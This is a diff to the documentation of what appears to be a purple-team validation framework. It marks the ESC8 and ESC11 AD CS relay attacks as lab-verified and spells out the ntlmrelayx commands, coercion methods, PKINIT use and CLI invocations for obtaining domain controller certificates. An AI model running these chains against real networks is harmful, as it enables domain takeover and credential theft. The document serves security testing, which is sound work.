@@ -434,16 +434,16 @@ the SAN/UPN, PKINITs with the issued PFX to get a TGT + NT hash, and uses it.
   ```
 - **Receipt:** `cert_issued_and_used`; PFX / NT hash scrubbed.
 
-### ESC8 (class `adcs`, terminal `cert_issued_and_used`, mutating, **unverified**)
+### ESC8 (class `adcs`, terminal `cert_issued_and_used`, mutating, **GOAD verified**)
 
 Coerce → relay → CA (HTTP Web-Enrollment). Starts an `ntlmrelayx --adcs` listener
 against `certsrv/certfnsh.asp`, coerces a privileged machine, relays its auth to get
 a DC/machine certificate, then PKINITs. Shares the listener chassis with COERCION /
 NTLM-RELAY.
 
-- **Recipe:** `N1 ESC8 = ntlmrelayx -t http://<ca_host>/certsrv/certfnsh.asp --adcs --template DomainController ; coerce <victim_dc> ; PKINIT with the issued pfx ; ROLLBACK destroy key material (recipe-known, NOT lab-proven)`
-- **Prerequisites:** domain creds; a coercible privileged machine; CA Web-Enrollment reachable without EPA. **Mutating** (cert issued) — rollback destroys key material. `verified_recipe=False`.
-- **Run:** `--target` → `ca_host`. Params: `ca_host`, `victim_dc` (default = CA host), `listener_host` (empty = framework-managed), `template` (default `DomainController`), `method` (`auto`/`petitpotam`/`printerbug`/`dfscoerce`).
+- **Recipe:** `ntlmrelayx -t http://<ca_host>/certsrv/certfnsh.asp --adcs --template DomainController ; coerce <victim_dc> ; PKINIT with the issued pfx ; destroy key material`.
+- **Prerequisites:** domain creds; a coercible privileged machine; CA Web-Enrollment reachable without EPA. **Mutating** (cert issued) — rollback destroys key material. `verified_recipe=True` after GOAD proof.
+- **Run:** `--target` → `ca_host`. Params: `ca_host`, `victim_dc` (default = configured DC), `listener_host` (empty = local interface routed to DC), `template` (default `DomainController`), `method` (`auto`/`petitpotam`/`printerbug`/`dfscoerce`). The listener needs an Impacket build compatible with its installed `pyOpenSSL`; the GOAD proof used an isolated Impacket 0.14 development build because Kali's 0.13.1 build failed certificate CSR creation with `pyOpenSSL` 26.4.
   ```bash
   python -m purplesploit.validation.cli run ESC8 \
     --domain <d> --dc-ip <ip> --user <u> --password <p> --target <ca_host> \
@@ -451,13 +451,13 @@ NTLM-RELAY.
   ```
 - **Chain edge:** `pre={S0_user_creds}` → `eff={dc_tgt}` (feeds DCSync).
 
-### ESC11 (class `adcs`, terminal `cert_issued_and_used`, mutating, **unverified**)
+### ESC11 (class `adcs`, terminal `cert_issued_and_used`, mutating, **GOAD verified**)
 
 ESC8's RPC-transport sibling: relays to the CA's RPC enrollment interface (MS-ICPR)
 when request encryption is not enforced. Identical chassis otherwise.
 
-- **Recipe:** `N1 ESC11 = ntlmrelayx -t rpc://<ca_host> -rpc-mode ICPR -icpr-ca-name <ca> --adcs ; coerce <victim_dc> ; PKINIT with the issued pfx ; ROLLBACK destroy key material (recipe-known, NOT lab-proven)`
-- **Prerequisites:** as ESC8, plus the CA's RPC/ICPR interface reachable without enforced request encryption. **Mutating**, `verified_recipe=False`.
+- **Recipe:** `ntlmrelayx -t rpc://<ca_host> -rpc-mode ICPR -icpr-ca-name <ca> --adcs --template DomainController ; coerce <victim_dc> ; PKINIT with the issued pfx ; destroy key material`.
+- **Prerequisites:** as ESC8, plus the CA's RPC/ICPR interface reachable without enforced request encryption. **Mutating**, `verified_recipe=True` after GOAD proof.
 - **Run:** `--target` → `ca_host`. Params: `ca_host`, `victim_dc`, `listener_host`, `template`, `method`, **plus `ca`** (the issuing CA name, required for `-icpr-ca-name`).
   ```bash
   python -m purplesploit.validation.cli run ESC11 \
